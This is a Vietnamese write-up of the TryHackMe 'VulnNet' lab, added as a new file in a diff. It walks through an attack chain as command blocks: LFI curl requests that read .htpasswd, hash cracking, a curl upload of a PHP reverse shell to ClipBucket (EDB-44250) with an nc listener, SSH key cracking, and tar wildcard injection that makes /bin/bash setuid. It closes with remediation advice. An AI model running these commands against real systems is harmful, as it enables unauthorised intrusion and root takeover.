@@ -1,0 +1,152 @@
+---
+title: 'VulnNet'
+description: 'Một LFI đọc .htpasswd để crack mật khẩu developer mở ra một vhost chạy ClipBucket; một lỗi upload ClipBucket không cần xác thực (EDB-44250) cho www-data, một backup world-readable làm lộ khóa SSH crack ra một user, và một cron root chạy tar với wildcard không trích dẫn bị hijack để lên root.'
+date: 2026-03-28
+platform: tryhackme
+room: 'VulnNet'
+roomUrl: 'https://tryhackme.com/room/vulnnet1'
+difficulty: medium
+tags:
+  - 'web'
+  - 'lfi'
+  - 'password-cracking'
+  - 'file-upload'
+  - 'rce'
+  - 'cve'
+  - 'privesc'
+  - 'linux'
+  - 'scheduled-tasks'
+vulnClasses:
+  - 'local file inclusion'
+  - 'weak credentials'
+  - 'unrestricted file upload'
+  - 'world-readable secret file'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải room "VulnNet" trên TryHackMe — một box Linux. Một_ **_LFI_** _đọc file_ _`.htpasswd`_ _của Apache, crack ra một mật khẩu developer mở ra một virtual host ẩn chạy_ **\*ClipBucket\*\***. Một lỗi upload không cần xác thực đã biết cho\* _`www-data`\*\*, một backup world-readable làm lộ một khóa SSH, và một cron_ _`root`_ _chạy_ _`tar`_ _với wildcard trong thư mục ta kiểm soát trao quyền root._
+
+> VulnNet là một bài luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu luyện tập được phép. Mật khẩu crack được, passphrase khóa SSH, mật khẩu DB, và cả hai flag hiển thị dạng `<redacted>` / `THM{<redacted>}` — giá trị thật trên box, được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`gobuster` tìm thấy vhost `broadcast.vulnnet.thm` (sau HTTP basic auth) → một **LFI** trên site chính đọc `/etc/passwd` và file **`.htpasswd`** của Apache → crack hash `developers` bằng John (`md5crypt`) → đăng nhập vào vhost, chạy **ClipBucket v4.0** → **EDB-44250** là một lỗi upload file tùy ý _không cần xác thực_ (`beats_uploader.php`) → upload một PHP shell → RCE dưới `www-data` → `/var/backups/ssh-backup.tar.gz` world-readable và chứa một `id_rsa` đã mã hóa → crack passphrase bằng `ssh2john` + John → SSH dưới `server-management` (user flag) → một cron `root` chạy `/var/opt/backupsrv.sh`, lệnh này `tar` `*` trong một thư mục ta sở hữu → **tar wildcard injection** (`--checkpoint` / `--checkpoint-action=exec=`) chạy script của ta dưới root → `chmod +s /bin/bash` → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+22/tcp open  ssh   OpenSSH 7.6p1 (Ubuntu)
+80/tcp open  http  Apache httpd 2.4.29 (Ubuntu)   # "VulnNet"
+```
+
+### **Lỗ hổng**
+
+Hai lỗi web mở box: một **LFI** làm lộ file mật khẩu của Apache, và một **CVE upload ClipBucket đã biết** (EDB-44250) chạm tới được khi đã crack mật khẩu vhost. Root là một **tar wildcard injection** kinh điển trong một cron `root`.
+
+<Callout type="insight">
+
+`tar czf archive *` khai triển `*` thành các tên file trong thư mục — và `tar` coi bất kỳ tên file nào _trông giống_ một option là option. Tạo các file tên `--checkpoint=1` và `--checkpoint-action=exec=sh test.sh`, và tar sẽ "nhiệt tình" chạy `test.sh`. Khi tar đó chạy từ một cron `root` trên thư mục bạn ghi được, script của bạn chạy dưới root. Lỗi là cái glob không trích dẫn, không phải tar.
+
+</Callout>
+
+### **Bước 1 — vhost + LFI → crack .htpasswd**
+
+```text
+gobuster vhost -w .../subdomains-top1million-5000.txt -u http://vulnnet.thm
+# broadcast.vulnnet.thm (401)  ->  thêm vào /etc/hosts
+# tham số page của site chính là một LFI:
+curl "http://vulnnet.thm/index.php?page=/etc/passwd"    # users: server-management, root
+curl "http://vulnnet.thm/index.php?page=.../.htpasswd"  # developers:$apr1$<redacted>
+john --wordlist=rockyou.txt hash                        # md5crypt -> developers : <redacted>
+```
+
+### **Bước 2 — ClipBucket EDB-44250 → www-data**
+
+Mã nguồn của vhost lộ ra `<!-- ClipBucket version 4.0 -->`. `searchsploit` tìm ra một lỗi upload không cần xác thực:
+
+```text
+searchsploit ClipBucket    # EDB-44250: unauth file upload / cmd injection / sqli
+curl -u developers:<redacted> -F "file=@revshell.php" -F "plupload=1" -F "name=revshell.php" \
+  "http://broadcast.vulnnet.thm/actions/beats_uploader.php"
+# truy cập đường dẫn upload được trả về -> reverse shell
+nc -lvnp 4444              # www-data
+```
+
+### **Bước 3 — backup world-readable → server-management (user flag)**
+
+```text
+cat /var/www/html/includes/dbconnect.php   # mysql admin:<redacted> (ngõ cụt)
+ls -l /var/backups/                         # ssh-backup.tar.gz (world-readable)
+```
+
+Exfil backup, crack passphrase của khóa đã mã hóa, rồi đăng nhập:
+
+```text
+tar xf ssh-backup.tar.gz                    # id_rsa (có passphrase)
+ssh2john id_rsa > rsa.hash
+john --format=SSH --wordlist=rockyou.txt rsa.hash   # passphrase: <redacted>
+ssh server-management@$IP -i id_rsa
+cat user.txt                                # THM{<redacted>}
+```
+
+### **Bước 4 — tar wildcard injection → root**
+
+```text
+cat /etc/crontab
+# */2 * * * * root /var/opt/backupsrv.sh
+cat /var/opt/backupsrv.sh
+#   cd /home/server-management/Documents ; tar czf $dest/$archive_file *   <- * không trích dẫn
+```
+
+Cron chạy dưới root và tar `*` bên trong một thư mục ta sở hữu. Cắm các tên file ma thuật để glob đút cho `tar` những option chạy script của ta:
+
+```text
+cd ~/Documents
+echo 'chmod +s /bin/bash' > test.sh
+echo '' > "--checkpoint-action=exec=sh test.sh"
+echo '' > --checkpoint=1
+# chờ lần chạy root tiếp theo (<= 2 phút), rồi:
+/bin/bash -p
+# whoami -> root
+cat /root/root.txt                          # THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một LFI không cần xác thực làm lộ file mật khẩu, một credential crack được mở ra một vhost có CVE upload không cần xác thực đã biết (thực thi mã từ xa dưới `www-data`), một backup khóa SSH world-readable cho một user shell, và một cron `root` chạy `tar *` trên thư mục ghi được leo lên root. Mọi giai đoạn đều từ xa hoặc cục-bộ-nhưng-tầm-thường và không cần exploit tự viết — một LFI, một CVE công khai, một backup đọc được, và một wildcard không trích dẫn.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Sửa LFI** (allow-list tên trang, không để input người dùng trong đường dẫn file) và không bao giờ phục vụ `.htpasswd`; dùng credential mạnh, duy nhất để một hash crack được trở nên vô dụng.
+- **Vá hoặc thay ClipBucket.** EDB-44250 là upload không cần xác thực — khóa chặt các endpoint `actions/*_uploader.php` và giữ app cập nhật.
+- **Không để backup khóa SSH world-readable.** Hạn chế quyền, dùng passphrase mạnh, và xoay khóa bị lộ.
+- **Không bao giờ** **`tar ... *`** **trong thư mục user ghi được từ một job đặc quyền.** Dùng danh sách file tường minh hoặc `tar ... --` với `find -exec`, trích dẫn và cố định đường dẫn, và đừng chạy backup trên thư mục mà user quyền thấp kiểm soát.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một LFI đọc file mật khẩu.** `.htpasswd` cộng John là một lần đăng nhập, không chỉ là chuyện tò mò.
+- **CVE đã biết là đường nhanh.** Một chuỗi phiên bản trong mã nguồn trang → `searchsploit` → một upload không cần xác thực.
+- **`tar`** **+ một wildcard trong thư mục ghi được là mã tùy ý.** `--checkpoint-action=exec=` là chiêu kinh điển, và một cron root biến nó thành root.
+
+VulnNet xâu bốn sai lầm thường ngày thành một chuỗi web-to-root gọn gàng. Cảm ơn bạn đã đọc.
